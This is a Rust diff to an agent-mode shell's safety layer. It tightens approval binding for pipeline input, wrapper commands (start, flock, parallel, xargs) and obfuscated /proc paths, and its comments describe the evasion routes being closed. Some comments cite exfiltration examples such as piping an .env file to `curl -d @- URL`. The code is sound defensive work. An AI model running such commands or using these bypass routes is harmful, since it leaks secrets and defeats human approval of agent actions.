@@ -3058,6 +3058,17 @@ impl Input {
     fn is_buffered(&self) -> bool {
         !self.real && self.live.is_none()
     }
+    /// Read a live pipe to its end (or to the run's deadline or budget) and
+    /// hold what it gave as a buffer, which a program is then given whole
+    /// (see `Shell::external`).
+    fn drain_live(&mut self) {
+        if self.live.is_none() {
+            return;
+        }
+        self.fill_all();
+        self.live = None;
+        self.eof = true;
+    }
 }
 
 /// The parts of the shell's state a subshell may change without the parent
@@ -3150,6 +3161,10 @@ thread_local! {
         const { std::cell::RefCell::new(None) };
 }
 
+/// The files the stages of the streaming pipelines now running have opened
+/// (see `open_target_inner`).
+static STREAM_OPENED: std::sync::Mutex<Vec<String>> = std::sync::Mutex::new(Vec::new());
+
 fn open_target_inner(path: &str, append: bool) -> Result<(), String> {
     // Round 75: `>>` (and `tee -a`) onto a file that holds a private key is
     // an edit of the key in place, refused in agent mode as `file_append` is.
@@ -3159,7 +3174,16 @@ fn open_target_inner(path: &str, append: bool) -> Result<(), String> {
             return Err(refusal);
         }
     }
-    let known = OPENED.with(|o| o.borrow().iter().any(|(p, _)| p == path));
+    // The stages of a streaming pipeline run on threads of their own: a file
+    // one of them opened (a later stage's `> f` or `tee f`, opened by the
+    // first) is known to the others, so its earlier state is recorded once,
+    // before it was truncated (round 96c).
+    let in_stream = STREAM_CTX.with(|c| c.borrow().is_some());
+    let known = OPENED.with(|o| o.borrow().iter().any(|(p, _)| p == path))
+        || (in_stream
+            && STREAM_OPENED
+                .lock()
+                .is_ok_and(|o| o.iter().any(|p| p == path)));
     let mark = crate::journal::mark();
     if !known {
         // The journal budget judges this step as it judges `write_file`'s: past
@@ -3176,6 +3200,11 @@ fn open_target_inner(path: &str, append: bool) -> Result<(), String> {
             vec![path.to_string()],
         );
         OPENED.with(|o| o.borrow_mut().push((path.to_string(), before)));
+        if in_stream {
+            if let Ok(mut o) = STREAM_OPENED.lock() {
+                o.push(path.to_string());
+            }
+        }
     }
     let res = write_file_unrecorded(path, b"", append);
     if res.is_err() && !known {
@@ -3294,7 +3323,61 @@ fn refuse_steering(sink: &mut Sink, name: &str, value: Option<&str>) -> bool {
 /// Like the run, it judges only in agent mode (`--explain` must call it with
 /// the agent mode in effect to get the agent's answer).
 pub(crate) fn env_program_refusal(argv: &[String]) -> Option<String> {
-    wrapped_env_refusal(argv, 0).or_else(|| program_words_refusal(argv, 0))
+    env_program_refusal_at(argv, 0)
+}
+
+fn env_program_refusal_at(argv: &[String], depth: usize) -> Option<String> {
+    if depth > 8 {
+        return None;
+    }
+    wrapped_env_refusal(argv, depth)
+        .or_else(|| program_words_refusal(argv, depth))
+        .or_else(|| loose_wrapper_refusal(argv, depth))
+}
+
+/// [`env_program_refusal`] for the wrappers whose command cannot be found
+/// by their options alone (round 96c): `start` takes a quoted title first
+/// (`start "" env ...`, `start "t" /b env ...`) and options with values
+/// (`/affinity 1`, `/node 0`), `flock` and `parallel` run a command written
+/// as one word (`flock f -c "env ..."`, `parallel ::: "env ..."`). Every
+/// place the command may start is judged: each word from which `env` or a
+/// wrapper runs, and each word with white space in it, read as a command.
+fn loose_wrapper_refusal(argv: &[String], depth: usize) -> Option<String> {
+    let base = program_base(argv.first()?);
+    let base = match script_wrapper(argv) {
+        Some(rest) => program_base(rest.first()?),
+        None => base,
+    };
+    if depth > 4
+        || !matches!(
+            base.as_str(),
+            "start" | "runas" | "flock" | "parallel" | "chroot"
+        )
+    {
+        return None;
+    }
+    let mut tries = 0;
+    for i in 1..argv.len() {
+        let w = &argv[i];
+        let name = program_base(w);
+        if name == "env" || COMMAND_WRAPPERS.iter().any(|(n, _, _)| *n == name) {
+            tries += 1;
+            if tries <= 4 {
+                if let Some(r) = env_program_refusal_at(&argv[i..], depth + 1) {
+                    return Some(r);
+                }
+            }
+        }
+        if w.chars().any(char::is_whitespace) {
+            let words = env_split_string(w);
+            if words.len() > 1 {
+                if let Some(r) = env_program_refusal_at(&words, depth + 1) {
+                    return Some(r);
+                }
+            }
+        }
+    }
+    None
 }
 
 thread_local! {
@@ -3479,6 +3562,25 @@ fn program_words_refusal(argv: &[String], depth: usize) -> Option<String> {
         }
     }
     program_words_refusal(cmd, depth + 1)
+}
+
+/// Whether `argv` runs `xargs`, directly or through a wrapper
+/// (`nice xargs prog`).
+fn runs_xargs(argv: &[String]) -> bool {
+    let mut c = argv;
+    for _ in 0..16 {
+        let Some(first) = c.first() else {
+            return false;
+        };
+        if program_base(first) == "xargs" {
+            return true;
+        }
+        match wrapped_command_index(c) {
+            Some(k) => c = &c[k..],
+            None => return false,
+        }
+    }
+    false
 }
 
 /// Whether `p` is a Windows device-namespace path (`\\?\`, `\\.\`,
@@ -4214,46 +4316,169 @@ fn msys_spellings(p: &str) -> Vec<String> {
                     )
                 })
         };
-        if let Some(rest) = p.strip_prefix("/proc/cygdrive") {
-            return drive(rest).into_iter().collect();
-        }
-        for own in ["/proc/self/cwd", "/proc/thread-self/cwd"] {
-            if let Some(rest) = p
-                .strip_prefix(own)
-                .filter(|r| r.is_empty() || r.starts_with('/'))
-            {
-                return std::env::current_dir()
-                    .map(|d| show(d.join(rest.trim_start_matches('/'))))
-                    .into_iter()
-                    .collect();
-            }
-        }
-        let p = match p.strip_prefix("/proc/self/root") {
-            Some(rest) if rest.is_empty() => "/",
-            Some(rest) if rest.starts_with('/') => rest,
-            _ => p,
+        let lower_prefix = |s: &str, prefix: &str| -> Option<usize> {
+            (s.len() >= prefix.len()
+                && s.is_char_boundary(prefix.len())
+                && s[..prefix.len()].eq_ignore_ascii_case(prefix)
+                && (s.len() == prefix.len() || s[prefix.len()..].starts_with('/')))
+            .then_some(prefix.len())
         };
         let mut out = Vec::new();
-        for r in msys_roots() {
-            if r.cygdrive != "/" {
-                if let Some(d) = p.strip_prefix(r.cygdrive.as_str()).and_then(drive) {
-                    out.push(d);
-                    continue;
-                }
-            } else if let Some(d) = drive(p) {
-                out.push(d);
-                continue;
-            }
-            let hit = r.mounts.iter().find(|(m, _)| {
-                p == m || (p.starts_with(m.as_str()) && p[m.len()..].starts_with('/'))
-            });
-            let resolved = match hit {
-                Some((m, win)) => win.join(p[m.len()..].trim_start_matches('/')),
-                None => r.root.join(p.trim_start_matches('/')),
-            };
-            let s = show(resolved);
+        let add = |s: String, out: &mut Vec<String>| {
             if !out.contains(&s) {
                 out.push(s);
+            }
+        };
+        // The path as the MSYS runtime may read it: its `.` and `..` taken
+        // as written (Cygwin's `normalize_posix_path`) and with
+        // `/proc/self/root` and `/proc/self/cwd` followed as the links they
+        // are (round 96c). Both readings are judged.
+        let mut walks = vec![msys_walk(p)];
+        let lexical = msys_walk(&lexical_posix(p));
+        if !walks.contains(&lexical) {
+            walks.push(lexical);
+        }
+        for walk in walks {
+            let p = match walk {
+                MsysWalk::Windows(b) => {
+                    add(show(b), &mut out);
+                    continue;
+                }
+                MsysWalk::Posix(p) => p,
+            };
+            let p = p.as_str();
+            if let Some(n) = lower_prefix(p, "/proc/cygdrive") {
+                if let Some(d) = drive(&p[n..]) {
+                    add(d, &mut out);
+                }
+                continue;
+            }
+            for r in msys_roots() {
+                if r.cygdrive != "/" {
+                    if let Some(d) =
+                        lower_prefix(p, r.cygdrive.as_str()).and_then(|n| drive(&p[n..]))
+                    {
+                        add(d, &mut out);
+                        continue;
+                    }
+                } else if let Some(d) = drive(p) {
+                    add(d, &mut out);
+                    continue;
+                }
+                // The runtime matches a mount point without regard to case.
+                let hit = r
+                    .mounts
+                    .iter()
+                    .find(|(m, _)| m.as_str() == "/" || lower_prefix(p, m).is_some());
+                let resolved = match hit {
+                    Some((m, win)) if m.as_str() != "/" => {
+                        win.join(p[m.len()..].trim_start_matches('/'))
+                    }
+                    Some((_, win)) => win.join(p.trim_start_matches('/')),
+                    None => r.root.join(p.trim_start_matches('/')),
+                };
+                add(show(resolved), &mut out);
+            }
+        }
+        out
+    }
+}
+
+/// Where [`msys_walk`] ends: a POSIX path from the root (no `.`, `..` or
+/// empty part left), or a Windows folder a `/proc/self/cwd` led to.
+#[cfg(windows)]
+#[derive(PartialEq)]
+enum MsysWalk {
+    Posix(String),
+    Windows(std::path::PathBuf),
+}
+
+/// `p` walked part by part as the MSYS runtime walks it: `.` and empty
+/// parts skipped, `..` taking off the part before (none at the root), and
+/// `/proc/self/root` (also `thread-self`, in any case) the root again and
+/// `/proc/self/cwd` the working directory, however often they come.
+#[cfg(windows)]
+fn msys_walk(p: &str) -> MsysWalk {
+    let mut base: Option<std::path::PathBuf> = None;
+    let mut stack: Vec<&str> = Vec::new();
+    for c in p.split('/') {
+        match c {
+            "" | "." => continue,
+            ".." => {
+                if stack.pop().is_none() {
+                    if let Some(b) = base.as_mut() {
+                        b.pop();
+                    }
+                }
+                continue;
+            }
+            c => stack.push(c),
+        }
+        if base.is_none() && stack.len() == 3 {
+            let me = stack[1].eq_ignore_ascii_case("self")
+                || stack[1].eq_ignore_ascii_case("thread-self");
+            if stack[0].eq_ignore_ascii_case("proc") && me {
+                if stack[2].eq_ignore_ascii_case("root") {
+                    stack.clear();
+                } else if stack[2].eq_ignore_ascii_case("cwd") {
+                    if let Ok(d) = std::env::current_dir() {
+                        base = Some(d);
+                        stack.clear();
+                    }
+                }
+            }
+        }
+    }
+    match base {
+        Some(mut b) => {
+            for c in stack {
+                b.push(c);
+            }
+            MsysWalk::Windows(b)
+        }
+        None => MsysWalk::Posix(format!("/{}", stack.join("/"))),
+    }
+}
+
+/// `p` with its `.`, `..` and repeated `/` taken off as written, with no
+/// part read as a link (Cygwin's `normalize_posix_path`).
+#[cfg(windows)]
+fn lexical_posix(p: &str) -> String {
+    let mut stack: Vec<&str> = Vec::new();
+    for c in p.split('/') {
+        match c {
+            "" | "." => {}
+            ".." => {
+                stack.pop();
+            }
+            c => stack.push(c),
+        }
+    }
+    format!("/{}", stack.join("/"))
+}
+
+/// The POSIX path an agent's `/proc/...` word names once `.`, `..`,
+/// `/proc/self/root` and `/proc/self/cwd` are walked as the MSYS runtime
+/// walks them (see [`msys_walk`]), each reading, lowercased; empty for a
+/// word that is not under `/proc` in any reading.
+fn proc_readings(p: &str) -> Vec<String> {
+    #[cfg(not(windows))]
+    {
+        let _ = p;
+        Vec::new()
+    }
+    #[cfg(windows)]
+    {
+        if !p.starts_with('/') {
+            return Vec::new();
+        }
+        let mut out = Vec::new();
+        for q in [p.to_string(), lexical_posix(p)] {
+            if let MsysWalk::Posix(w) = msys_walk(&q) {
+                let w = w.to_ascii_lowercase();
+                if (w == "/proc" || w.starts_with("/proc/")) && !out.contains(&w) {
+                    out.push(w);
+                }
             }
         }
         out
@@ -4357,34 +4582,37 @@ fn unresolved_proc_refusal(program: &str, args: &[String]) -> Option<String> {
     }
     for w in args {
         for piece in operand_pieces(w) {
-            let Some(rest) = piece.strip_prefix("/proc/") else {
-                continue;
-            };
-            let first = rest.split('/').next().unwrap_or("");
-            let known = matches!(first, "cygdrive")
-                || (matches!(first, "self" | "thread-self")
-                    && (rest
-                        .split('/')
-                        .nth(1)
-                        .is_none_or(|s| s == "cwd" || s == "root")
-                        || matches!(
-                            rest.split_once('/').map(|x| x.1),
-                            Some("fd/0" | "fd/1" | "fd/2" | "fd")
-                        )));
-            let per_process = first.bytes().all(|b| b.is_ascii_digit())
-                || matches!(first, "self" | "thread-self");
-            if known || !(per_process || first.starts_with("registry") || first == "sys") {
-                continue;
-            }
-            let name = program.rsplit(['/', '\\']).next().unwrap_or(program);
-            let e = crate::safety::policy_deny(
+            // Each reading of the word as the runtime may walk it (round
+            // 96c: `/PROC/12/cwd`, `/proc/self/root/proc/12/cwd`).
+            for reading in proc_readings(piece) {
+                let rest = reading.strip_prefix("/proc/").unwrap_or("");
+                let first = rest.split('/').next().unwrap_or("");
+                let known = rest.is_empty()
+                    || matches!(first, "cygdrive")
+                    || (matches!(first, "self" | "thread-self")
+                        && (rest
+                            .split('/')
+                            .nth(1)
+                            .is_none_or(|s| s == "cwd" || s == "root")
+                            || matches!(
+                                rest.split_once('/').map(|x| x.1),
+                                Some("fd/0" | "fd/1" | "fd/2" | "fd")
+                            )));
+                let per_process = first.bytes().all(|b| b.is_ascii_digit())
+                    || matches!(first, "self" | "thread-self");
+                if known || !(per_process || first.starts_with("registry") || first == "sys") {
+                    continue;
+                }
+                let name = program.rsplit(['/', '\\']).next().unwrap_or(program);
+                let e = crate::safety::policy_deny(
                 name,
                 format!(
                     "access denied: '{piece}' is a /proc path an MSYS program resolves to something this shell cannot judge (another process's files or folders, the registry)"
                 ),
                 "this is a security policy, not a malformed call; name the file by its own path",
             );
-            return Some(e.to_string());
+                return Some(e.to_string());
+            }
         }
     }
     None
@@ -7351,6 +7579,10 @@ impl Shell {
         let gones: Vec<std::sync::Arc<std::sync::atomic::AtomicBool>> = (0..n)
             .map(|_| std::sync::Arc::new(std::sync::atomic::AtomicBool::new(false)))
             .collect();
+        // The read end of each pipe, handed back by its reader when it ends,
+        // so that the writer can tell a write made after that (see
+        // `wait_streaming`).
+        let orphans: Vec<Orphan> = (0..n).map(|_| Orphan::default()).collect();
         let err_mode = sink.err_mode;
         let remaining = crate::safety::remaining_deadline();
         let local_deadline = LOCAL_DEADLINE.with(|d| d.get());
@@ -7358,13 +7590,31 @@ impl Shell {
         let jmark = crate::journal::mark();
         let pre_len = PREOPENED.with(|x| x.borrow().len());
         let opened_len = OPENED.with(|o| o.borrow().len());
+        let stream_opened_len = STREAM_OPENED.lock().map_or(0, |o| o.len());
         let mut caller_input = Some(std::mem::replace(stdin, Input::buf(Vec::new())));
         let mut handles = Vec::with_capacity(n - 1);
         for k in 0..n - 1 {
             let mut shell = self.clone();
-            let cmd = p.cmds[k].clone();
+            let mut cmd = p.cmds[k].clone();
             let later: Vec<Cmd> = p.cmds[k + 1..].to_vec();
+            // An in-process tool reading an endless device reads a pipe
+            // written with its bytes (see `device_stage`); the caller's own
+            // input is given back untouched.
+            let mut give_back: Option<Input> = None;
+            let mut device_input: Option<Input> = None;
+            if k == 0 {
+                if let Some((c, random)) = device_stage(&cmd) {
+                    if let Some(r) = device_pipe(random) {
+                        cmd = c;
+                        give_back = caller_input.take();
+                        device_input = Some(Input::live(r, false));
+                    }
+                }
+            }
             let input = match k {
+                0 if device_input.is_some() => device_input
+                    .take()
+                    .unwrap_or_else(|| Input::buf(Vec::new())),
                 0 => caller_input
                     .take()
                     .unwrap_or_else(|| Input::buf(Vec::new())),
@@ -7376,8 +7626,14 @@ impl Shell {
             let pipe = writers[k].take();
             let stage_gate = std::sync::Arc::clone(&gate);
             let gone = std::sync::Arc::clone(&gones[k]);
+            let orphan = std::sync::Arc::clone(&orphans[k]);
+            let before_orphan = (k > 0).then(|| std::sync::Arc::clone(&orphans[k - 1]));
             let before = (k > 0).then(|| std::sync::Arc::clone(&gones[k - 1]));
-            let upstream = (k > 0).then(|| upstream_binding(&p.cmds[..k]));
+            let upstream = if k > 0 {
+                upstream_binding(&p.cmds[..k])
+            } else {
+                None
+            };
             let exec_redirs = exec_redirs.clone();
             let spawned = std::thread::Builder::new()
                 .name(format!("ish-stage-{k}"))
@@ -7398,6 +7654,7 @@ impl Shell {
                             gone,
                             gate: (k == 0).then(|| std::sync::Arc::clone(&stage_gate)),
                             upstream,
+                            orphan,
                         })
                     });
                     shell.loop_depth = 0;
@@ -7423,8 +7680,17 @@ impl Shell {
                     // Closing this stage's ends tells the stages around it.
                     drop(stage.pipe.take());
                     let input = if k == 0 {
-                        Some(input)
+                        match give_back {
+                            Some(back) => {
+                                drop(input);
+                                Some(back)
+                            }
+                            None => Some(input),
+                        }
                     } else {
+                        if let Some(slot) = before_orphan {
+                            hand_back(&mut input, &slot);
+                        }
                         drop(input);
                         None
                     };
@@ -7472,11 +7738,13 @@ impl Shell {
         let cmd = &p.cmds[n - 1];
         let outer_ctx = STREAM_CTX.with(|c| c.borrow_mut().take());
         let outer_gone = outer_ctx.as_ref().map(|c| std::sync::Arc::clone(&c.gone));
+        let outer_orphan = outer_ctx.as_ref().map(|c| std::sync::Arc::clone(&c.orphan));
         STREAM_CTX.with(|c| {
             *c.borrow_mut() = Some(StreamCtx {
                 gone: outer_gone.unwrap_or_else(|| std::sync::Arc::clone(&gones[n - 1])),
                 gate: None,
-                upstream: Some(upstream_binding(&p.cmds[..n - 1])),
+                upstream: upstream_binding(&p.cmds[..n - 1]),
+                orphan: outer_orphan.unwrap_or_else(|| std::sync::Arc::clone(&orphans[n - 1])),
             })
         });
         let saved = self.subshell_state();
@@ -7495,6 +7763,7 @@ impl Shell {
             sink.broken = true;
         }
         drop(stage.pipe.take());
+        hand_back(&mut input, &orphans[n - 2]);
         drop(input);
         gones[n - 2].store(true, std::sync::atomic::Ordering::SeqCst);
         self.subst_depth -= bump;
@@ -7540,8 +7809,14 @@ impl Shell {
         }
         PREOPENED.with(|x| x.borrow_mut().truncate(pre_len));
         OPENED.with(|o| o.borrow_mut().truncate(opened_len));
+        if let Ok(mut o) = STREAM_OPENED.lock() {
+            o.truncate(stream_opened_len);
+        }
+        // A stage that ended first sealed the files a later one wrote after
+        // (`env echo x | env cat > f`): they are sealed again now that every
+        // stage is done, so `undo` restores them (round 96c).
         if crate::journal::mark() > jmark {
-            crate::journal::seal_steps(jmark);
+            crate::journal::reseal_steps(jmark);
         }
         Some(statuses)
     }
@@ -7683,6 +7958,9 @@ impl Shell {
         let mut bound: Vec<String> = Vec::new();
         let mut d1 = Dest::Out;
         let mut d2 = Dest::Err;
+        // Which open each descriptor's file came from: `>f 2>f` opens `f`
+        // twice, each at offset 0, where `>f 2>&1` shares one open (round 96c).
+        let (mut open1, mut open2, mut opened_n) = (0u32, 0u32, 0u32);
         // The files to open, in the order the redirections name them.
         let mut opens: Vec<Pending> = Vec::new();
         // When a later redirection fails (expansion error, ambiguous redirect,
@@ -7810,10 +8088,13 @@ impl Shell {
                         bound.push(format!("{fd}{op}{}", resolved_for_binding(p)));
                         opens.push(Pending::Open(p.clone(), *append));
                     }
+                    opened_n += 1;
                     if *fd == 2 {
                         d2 = dest;
+                        open2 = opened_n;
                     } else {
                         d1 = dest;
+                        open1 = opened_n;
                     }
                 }
                 Redir::Both(target) => {
@@ -7849,12 +8130,16 @@ impl Shell {
                     }
                     d1 = dest.clone();
                     d2 = dest;
+                    opened_n += 1;
+                    (open1, open2) = (opened_n, opened_n);
                 }
                 Redir::Dup { from: 2, to: 1 } => {
                     d2 = d1.clone();
+                    open2 = open1;
                 }
                 Redir::Dup { from: 1, to: 2 } => {
                     d1 = d2.clone();
+                    open1 = open2;
                 }
                 Redir::Dup { .. } => {}
             }
@@ -7878,9 +8163,14 @@ impl Shell {
                 return flow;
             }
         }
+        // One file opened twice for writing (`>f 2>f`): each descriptor
+        // writes from offset 0, so what is written later lies over what was
+        // written before, as in bash, where the error written after the
+        // output (`{ echo out; echo err >&2; } >f 2>f`) is what `f` holds.
+        let split = d1 == d2 && matches!(d1, Dest::File(_, false)) && open1 != open2;
         // Both descriptors going to one place keep their order (merged); else
         // standard error is captured to be sent on its own.
-        let err_mode = if d1 == d2 {
+        let err_mode = if d1 == d2 && !split {
             ErrMode::Merge
         } else if d2 == Dest::Null {
             ErrMode::Null
@@ -7970,6 +8260,14 @@ impl Shell {
         if !local.parent_err.is_empty() {
             let early = std::mem::take(&mut local.parent_err);
             sink.ewrite(&early);
+        }
+        if split {
+            let out = std::mem::take(&mut local.out);
+            if let Err(msg) = d1.write(&out, sink) {
+                sink.eline(&msg);
+                self.last = 1;
+                return Flow::Next(1);
+            }
         }
         if err_mode == ErrMode::Capture {
             let err = std::mem::take(&mut local.err);
@@ -9649,6 +9947,17 @@ impl Shell {
             sink.eline(&message);
             return 2;
         }
+        // A command word with a `/` that ends in `/` names a directory, not
+        // a program: bash's `Is a directory` (126) or, when there is none,
+        // `No such file or directory` (127) (round 96c).
+        if let Some(name) = argv.first().filter(|n| n.ends_with('/')) {
+            if std::path::Path::new(name).is_dir() {
+                sink.eline(&format!("{SHELL_NAME}: {name}: Is a directory"));
+                return 126;
+            }
+            sink.eline(&format!("{SHELL_NAME}: {name}: No such file or directory"));
+            return 127;
+        }
         // What the child gets beyond this process's environment (exports and
         // prefix assignments) is part of what is approved.
         let pairs = self.child_env_pairs(env);
@@ -9662,6 +9971,30 @@ impl Shell {
         let child_env: Vec<(String, String)> = deduped.into_iter().collect();
         let removed = self.removed_env(&child_env);
         let mut redirs = EXEC_REDIRS.with(|r| r.borrow().clone());
+        // In a pipeline whose stages run at the same time (round 94c) the
+        // bytes a program reads from the stage before are not known when it
+        // starts. In agent mode they are read here first, all of them (held
+        // within the memory budget, as any stage's input is), so that the
+        // approval below binds them and the program is given exactly those
+        // (round 96c): a script or a program before it whose output changes
+        // (`sh gen.sh | curl -d @- URL` after `gen.sh` is rewritten, a
+        // program that reads a file it does not name) needs a new approval.
+        // Only a literal in-process `yes` is bound by its words, as its bytes
+        // are a function of them and never end.
+        if stdin.live.is_some() && crate::safety::current_mode() == crate::safety::Mode::Agent {
+            match STREAM_CTX.with(|c| c.borrow().as_ref().and_then(|c| c.upstream.clone())) {
+                Some(up) => redirs.push(up),
+                None => {
+                    stdin.drain_live();
+                    if let Some(flow) = self.deadline_stop(sink) {
+                        return match flow {
+                            Flow::Next(c) | Flow::Exit(c) => c,
+                            _ => 1,
+                        };
+                    }
+                }
+            }
+        }
         // What a pipeline gives the program on its standard input is part of
         // what is approved (round 90c): `echo ok | curl -d @- URL` approved
         // does not approve `cat s.env | curl -d @- URL`. The earlier stages
@@ -9670,14 +10003,30 @@ impl Shell {
         if let Some(digest) = piped_stdin_digest(stdin) {
             redirs.push(format!("|stdin sha256:{digest}"));
         }
-        // In a pipeline whose stages run at the same time the bytes are not
-        // known before the program starts: the commands that write them are
-        // bound instead (round 94c, see `stream_plan`).
-        if stdin.live.is_some() {
-            if let Some(up) =
-                STREAM_CTX.with(|c| c.borrow().as_ref().and_then(|c| c.upstream.clone()))
-            {
-                redirs.push(up);
+        // `xargs PROG` runs PROG on the names it reads: each that names a
+        // file is bound by its content, as a file named in the words is
+        // (round 96c: `echo p.py | xargs python` approved did not approve
+        // `p.py` rewritten).
+        if crate::safety::current_mode() == crate::safety::Mode::Agent && runs_xargs(argv) {
+            let mut rest: Vec<u8> = if stdin.is_buffered() {
+                stdin.data.get(stdin.pos..).unwrap_or_default().to_vec()
+            } else {
+                Vec::new()
+            };
+            // A `<` file it reads (`xargs prog < list`).
+            for r in redirs.iter().filter_map(|r| r.strip_prefix('<')) {
+                use std::io::Read;
+                if let Ok(f) = std::fs::File::open(r) {
+                    let _ = f.take(1 << 20).read_to_end(&mut rest);
+                    rest.push(b'\n');
+                }
+            }
+            let text = String::from_utf8_lossy(&rest).into_owned();
+            for w in text.split_whitespace().take(256) {
+                let w = w.trim_matches(['\'', '"']);
+                if !w.is_empty() && has_file(w) {
+                    redirs.push(format!("<{w}"));
+                }
             }
         }
         // A file a word names only as an MSYS program or a link-following
@@ -9705,6 +10054,13 @@ impl Shell {
             sink.refusal_line(&refusal);
             return POLICY_DENY_STATUS;
         }
+        // A variable the child would get that no approval may pass (an
+        // exported `TZ` given a path after a bare `export TZ`) is refused
+        // before an approval is asked for, not after (round 96c).
+        if let Some(refusal) = self.steering_refusal(env) {
+            sink.refusal_line(&refusal);
+            return POLICY_DENY_STATUS;
+        }
         if let Err(e) = crate::safety::guard_exec_env(
             "posix",
             argv.join(" "),
@@ -9715,10 +10071,6 @@ impl Shell {
         ) {
             sink.refusal_line(&e.to_string());
             return e.code.exit_code();
-        }
-        if let Some(refusal) = self.steering_refusal(env) {
-            sink.refusal_line(&refusal);
-            return POLICY_DENY_STATUS;
         }
         // What the program writes is the product of this approved command: a
         // later command that names it is bound by its path (see
@@ -10450,7 +10802,24 @@ impl Shell {
         });
         let guard = bounded.then(|| crate::builtins::TreeGuard::new(&child));
         let gone = STREAM_CTX.with(|c| c.borrow().as_ref().map(|c| c.gone.clone()));
-        let mut gone_since: Option<std::time::Instant> = None;
+        let orphan = STREAM_CTX.with(|c| c.borrow().as_ref().map(|c| c.orphan.clone()));
+        // Set when the program wrote to its pipe after the reader had ended
+        // (Windows: see `hand_back`).
+        let wrote_late = std::sync::Arc::new(std::sync::atomic::AtomicBool::new(false));
+        let released = std::sync::Arc::new(std::sync::atomic::AtomicBool::new(false));
+        if let Some(o) = orphan.as_ref() {
+            if let Ok(mut s) = o.lock() {
+                s.writers += 1;
+            }
+        }
+        // On every way out (also the early return when the run ends), the
+        // pipe a watcher holds is let go, so a relay writing to it is not
+        // left blocked on a full pipe.
+        let release = ReleaseWriter {
+            released: std::sync::Arc::clone(&released),
+            orphan: orphan.clone(),
+        };
+        let mut watching = false;
         let (mut killed, mut timed_out) = (false, false);
         let status = loop {
             match child.try_wait() {
@@ -10476,13 +10845,43 @@ impl Shell {
                 }
                 return ended;
             }
-            let stale = gone
+            // The reader has ended. In bash the program is ended by SIGPIPE
+            // at its next write, and a program that does not write again
+            // runs to its end (round 96c). Elsewhere the OS does that; on
+            // Windows the read end is kept and watched, and the program is
+            // ended when it writes to it. A reader that is a program, or
+            // one whose pipe was not handed back, closed the pipe, and the
+            // program's next write fails as it does elsewhere.
+            let reader_ended = gone
                 .as_ref()
-                .is_some_and(|g| g.load(std::sync::atomic::Ordering::SeqCst))
-                && gone_since
-                    .get_or_insert_with(std::time::Instant::now)
-                    .elapsed()
-                    > std::time::Duration::from_secs(1);
+                .is_some_and(|g| g.load(std::sync::atomic::Ordering::SeqCst));
+            if reader_ended && !watching && cfg!(windows) {
+                let pipe = orphan
+                    .as_ref()
+                    .and_then(|o| o.lock().ok().and_then(|mut s| s.pipe.take()));
+                if let Some(mut pipe) = pipe {
+                    watching = true;
+                    let flag = std::sync::Arc::clone(&wrote_late);
+                    let done = std::sync::Arc::clone(&released);
+                    let _ = std::thread::Builder::new()
+                        .name("ish-late-write".to_string())
+                        .spawn(move || {
+                            // The first byte is a write after the reader
+                            // ended. The pipe is then held, unread, until the
+                            // program is ended: a full pipe stops it from
+                            // writing on, and a closed one would not end it.
+                            let mut b = [0u8; 1];
+                            if matches!(pipe.read(&mut b), Ok(1)) {
+                                flag.store(true, std::sync::atomic::Ordering::SeqCst);
+                                while !done.load(std::sync::atomic::Ordering::SeqCst) {
+                                    std::thread::sleep(std::time::Duration::from_millis(5));
+                                }
+                            }
+                        });
+                }
+            }
+            let stale =
+                reader_ended && watching && wrote_late.load(std::sync::atomic::Ordering::SeqCst);
             if expired || stale {
                 match &guard {
                     Some(g) => g.kill(&mut child),
@@ -10496,6 +10895,12 @@ impl Shell {
             }
             std::thread::sleep(std::time::Duration::from_millis(5));
         };
+        drop(release);
+        // A program that wrote after its reader had ended, then ended by
+        // itself before it was stopped, died of SIGPIPE at that write in bash.
+        if watching && wrote_late.load(std::sync::atomic::Ordering::SeqCst) && !timed_out {
+            killed = true;
+        }
         let err = err_thread.map(|t| t.join().unwrap_or_default());
         if let Some(err) = err {
             if !err.is_empty() {
@@ -11279,6 +11684,14 @@ fn tool_use(name: &str, args: &[String]) -> StageUse {
             let t = ToolArgs::new(args, "nc", &["lines", "bytes"]);
             if t.reads_files() || t.has("z", &["zero-terminated"]) {
                 USE_OTHER
+            } else if t
+                .value("nc", &["lines", "bytes"])
+                .is_some_and(|v| v.starts_with('-'))
+            {
+                // `head -n -2` prints all but the last lines: it reads all of
+                // its input, and what it leaves unread on a trial is the tail
+                // it holds back, not a sign that it stopped (round 96c).
+                USE_WHOLE
             } else {
                 USE_LIMITER
             }
@@ -11657,6 +12070,108 @@ fn endless_plan(p: &Pipeline) -> bool {
 // after its reader has gone). How the reader or a filter is spelled plays no
 // part, and no stage is ever run twice.
 
+/// A pipe's read end a reader that has ended hands to its writer.
+type Orphan = std::sync::Arc<std::sync::Mutex<OrphanSlot>>;
+
+/// Ends the watch of [`Shell::wait_streaming`] when dropped: the watcher lets
+/// the pipe go, and, when no program of the stage writes to it any more, a
+/// read end handed back meanwhile is closed, so what the stage writes next
+/// fails.
+struct ReleaseWriter {
+    released: std::sync::Arc<std::sync::atomic::AtomicBool>,
+    orphan: Option<Orphan>,
+}
+
+impl Drop for ReleaseWriter {
+    fn drop(&mut self) {
+        self.released
+            .store(true, std::sync::atomic::Ordering::SeqCst);
+        if let Some(o) = self.orphan.as_ref() {
+            if let Ok(mut s) = o.lock() {
+                s.writers = s.writers.saturating_sub(1);
+                if s.writers == 0 {
+                    s.pipe = None;
+                }
+            }
+        }
+    }
+}
+
+/// See [`hand_back`].
+#[derive(Default)]
+struct OrphanSlot {
+    /// How many programs of the writing stage are running now.
+    writers: usize,
+    pipe: Option<std::io::PipeReader>,
+}
+
+/// At the end of a reader stage on Windows: keep the read end of its pipe
+/// (in `slot`) rather than close it, with what is still unread in it taken
+/// out, so a program writing to it is seen to write again. Windows has no
+/// SIGPIPE: a program that ignores a failed write goes on, where bash's is
+/// ended by the signal at its next write (round 96c, see `wait_streaming`).
+/// Elsewhere the pipe is closed, and the program gets SIGPIPE itself.
+fn hand_back(input: &mut Input, slot: &Orphan) {
+    if !cfg!(windows) {
+        return;
+    }
+    let Some(live) = input.live.take() else {
+        return;
+    };
+    let mut pipe = live.pipe;
+    discard_available(&mut pipe);
+    // Only a program the writer is running now is watched: an in-process
+    // writer (`yes`) learns of the end from its own failed write, so the
+    // pipe is closed for it.
+    if let Ok(mut s) = slot.lock() {
+        if s.writers > 0 {
+            s.pipe = Some(pipe);
+        }
+    }
+}
+
+/// Read and drop what a pipe holds now, without waiting for more.
+#[cfg(windows)]
+fn discard_available(pipe: &mut std::io::PipeReader) {
+    use std::os::windows::io::AsRawHandle;
+    #[link(name = "kernel32")]
+    extern "system" {
+        fn PeekNamedPipe(
+            pipe: *mut std::ffi::c_void,
